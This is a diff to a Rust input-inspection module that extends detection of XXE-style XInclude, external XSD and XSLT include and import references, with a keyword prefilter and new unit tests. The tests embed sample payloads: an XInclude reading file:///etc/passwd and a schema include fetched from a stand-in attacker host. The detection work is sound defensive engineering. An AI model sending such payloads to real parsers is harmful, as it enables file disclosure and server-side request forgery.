@@ -91,7 +91,14 @@ fn xxe_deser_prefilter_ac() -> &'static AhoCorasick {
                 "<!doctype",
                 "<!entity",
                 "<xi:include",
+                "2001/xinclude",
                 "schemalocation=",
+                "xs:include",
+                "xsd:include",
+                "xs:import",
+                "xsd:import",
+                "xsl:include",
+                "xsl:import",
                 "<!--#",
                 "@type",
                 "ro0ab",
@@ -1063,6 +1070,76 @@ fn is_arithmetic_probe(compact: &str) -> bool {
     op_count >= 2
 }
 
+fn has_external_xml_schema_or_xsl_ref(lower: &str) -> bool {
+    let is_external_non_w3 = |val: &str| -> bool {
+        val.split_ascii_whitespace().any(|tok| {
+            let t = tok.trim_matches(['"', '\'']);
+            let has_scheme = t.starts_with("http://")
+                || t.starts_with("https://")
+                || t.starts_with("file://")
+                || t.starts_with("ftp://");
+            has_scheme
+                && !t.contains("://www.w3.org/")
+                && !t.contains("://w3.org/")
+                && !t.contains("://schemas.xmlsoap.org/")
+        })
+    };
+    for attr in ["schemalocation=", "nonamespaceschemalocation="] {
+        let mut search = 0usize;
+        while let Some(rel) = lower[search..].find(attr) {
+            let val_start = search + rel + attr.len();
+            let rest = lower[val_start..].trim_start();
+            let attr_val = if let Some(q) = rest.as_bytes().first().copied().filter(|&b| b == b'"' || b == b'\'') {
+                let inner = &rest[1..];
+                inner.split(q as char).next().unwrap_or("")
+            } else {
+                rest.split(|c: char| c.is_ascii_whitespace() || c == '>').next().unwrap_or("")
+            };
+            if is_external_non_w3(attr_val) {
+                return true;
+            }
+            search = val_start;
+        }
+    }
+    for tag in [
+        "<xs:include",
+        "<xsd:include",
+        "<xs:import",
+        "<xsd:import",
+        "<xsl:include",
+        "<xsl:import",
+    ] {
+        let mut search = 0usize;
+        while let Some(rel) = lower[search..].find(tag) {
+            let t_start = search + rel;
+            let t_end = lower[t_start..]
+                .find('>')
+                .map(|p| t_start + p)
+                .unwrap_or(lower.len());
+            let tag_slice = &lower[t_start..t_end];
+            for attr in ["schemalocation=", "namespace=", "href="] {
+                if let Some(p) = tag_slice.find(attr) {
+                    let rest = tag_slice[p + attr.len()..].trim_start();
+                    let attr_val = if let Some(q) =
+                        rest.as_bytes().first().copied().filter(|&b| b == b'"' || b == b'\'')
+                    {
+                        rest[1..].split(q as char).next().unwrap_or("")
+                    } else {
+                        rest.split(|c: char| c.is_ascii_whitespace() || c == '/' || c == '>')
+                            .next()
+                            .unwrap_or("")
+                    };
+                    if is_external_non_w3(attr_val) {
+                        return true;
+                    }
+                }
+            }
+            search = t_end.saturating_add(1).min(lower.len());
+        }
+    }
+    false
+}
+
 /// XXE (XML External Entity & External DTD Subset) & Unsafe Deserialization (Fastjson / Java / XStream / PHP / YAML / NoSQL / LDAP / SSI).
 pub fn inspect_xxe_and_deser(location: &str, input: &str) -> Option<Finding> {
     if location.contains("[$") {
@@ -1147,8 +1224,12 @@ pub fn inspect_xxe_and_deser(location: &str, input: &str) -> Option<Finding> {
         }
     }
 
-    // 1C. XInclude injection (`<xi:include ... href=...`) & External XML Schema SSRF (`schemaLocation="http...`)
-    if lower.contains("<xi:include") && lower.contains("href=") {
+    // 1C. XInclude injection (any namespace prefix bound to `2001/xinclude` OR `<xi:include`)
+    // and External XML Schema / XSLT inclusion (`schemaLocation`, `<xs:include>`, `<xsl:import>`, etc.)
+    if (lower.contains("<xi:include")
+        || (lower.contains("2001/xinclude") && lower.contains("include")))
+        && lower.contains("href=")
+    {
         return Some(Finding {
             layer: Layer::L1WebSemantic,
             category: "xxe".into(),
@@ -1157,14 +1238,11 @@ pub fn inspect_xxe_and_deser(location: &str, input: &str) -> Option<Finding> {
             score: 90,
             location: location.into(),
             matched_sample: truncate(input, 120),
-            explanation: "XML XInclude external resource inclusion (`<xi:include>`) detected".into(),
-            token_trace: Some("xml=xi:include".into()),
+            explanation: "XML XInclude external resource inclusion (`2001/XInclude`) detected".into(),
+            token_trace: Some("xml=xinclude".into()),
         });
     }
-    if (lower.contains("schemalocation=") || lower.contains("nonamespaceschemalocation="))
-        && (lower.contains("http://") || lower.contains("https://"))
-        && !lower.contains("w3.org/")
-    {
+    if has_external_xml_schema_or_xsl_ref(&lower) {
         return Some(Finding {
             layer: Layer::L1WebSemantic,
             category: "xxe".into(),
@@ -1173,7 +1251,7 @@ pub fn inspect_xxe_and_deser(location: &str, input: &str) -> Option<Finding> {
             score: 85,
             location: location.into(),
             matched_sample: truncate(input, 120),
-            explanation: "XML external schemaLocation reference detected".into(),
+            explanation: "XML external schemaLocation / XSD / XSLT resource inclusion detected".into(),
             token_trace: Some("xml=external_schema".into()),
         });
     }
@@ -1829,6 +1907,24 @@ mod tests {
         assert!(inspect_xxe_and_deser(
             "body.raw",
             r#"<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Strict//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">"#
+        )
+        .is_none());
+
+        // Arbitrary namespace-prefix XML XInclude & external XSD schemaLocation alongside W3C xmlns
+        assert!(inspect_xxe_and_deser(
+            "body.raw",
+            r#"<?xml version="1.0"?><x xmlns:a="http://www.w3.org/2001/XInclude"><a:include href="file:///etc/passwd" parse="text"/></x>"#
+        )
+        .is_some());
+        assert!(inspect_xxe_and_deser(
+            "body.raw",
+            r#"<?xml version="1.0"?><xs:schema xmlns:xs="http://www.w3.org/2001/XMLSchema"><xs:include schemaLocation="http://attacker.test/evil.xsd"/></xs:schema>"#
+        )
+        .is_some());
+        // Benign W3C schemaLocation must NOT FP
+        assert!(inspect_xxe_and_deser(
+            "body.raw",
+            r#"<root xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:schemaLocation="http://www.w3.org/2001/XMLSchema http://www.w3.org/2001/XMLSchema.xsd"/>"#
         )
         .is_none());
 
